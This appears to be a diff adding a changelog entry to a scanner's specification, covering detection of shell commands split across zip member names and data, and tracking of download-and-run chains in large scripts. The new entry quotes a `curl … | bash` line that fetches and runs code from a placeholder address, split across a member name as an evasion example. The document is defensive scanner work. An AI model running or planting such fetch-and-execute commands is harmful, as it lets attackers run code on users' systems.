@@ -5,6 +5,10 @@ for the current document map. Newest first.
 
 ---
 
+**Changelog from v1.109 (2026-12-09):** §6.2: the masked raw scan of a zip now joins shell lines that cross an edge of masked member data (#464). A stored member named `x;curl http://203.0.113.9/p | ` with data `bash\n` runs `curl … | bash` under bash, zsh and sh (version-needed 10), yet the masked copy saw `curl … | ` then NULs and the member scan saw only `bash`. At each span edge `suspicious-strings` now rebuilds the line from the raw bytes (NULs dropped, at most 4 KiB each side) and adds only the patterns the whole line matches but neither side does, so a member's own first line still counts once. Nested zips' masked copies are not joined yet (#492).
+
+---
+
 **Changelog from v1.108 (2026-12-09):** §5.2: `quarantine-strip-exec` now tracks its chain across stream windows and crosses variable variants. A command's variable-candidate variants were paired by index between tokens; they are now also crossed (`--output-dir $D -o $F` with several values each), capped at 16 combinations per command and charged to the existing command and byte budgets. The chain state (variable assignments, `cd` state, temp-dir downloads, strips, chmods and runs) is carried from window to window of the streamed scan, so a script over 8 MiB whose steps sit in different windows matches. The carried state is capped at 256 entries of at most 1 KiB per list (about 1 MiB of paths, plus the 64 variables); past that the oldest entry is dropped, and a script whose best match is below the top weight (15) after dropping a step that could have mattered is marked incomplete (`NotApplicable` when nothing matched), never clean. Every window is analysed in full, so step order across windows does not matter; the command and fan-out budgets are per window. The partial line at a window's inner edges is skipped (the overlap replays it whole). Strips, chmods and runs are tracked only on a temp-dir, relative or `$VAR` path, since no other path can pair with a tracked download; a variable name dropped at the 64-name cap counts as a drop (#473).
 
 ---
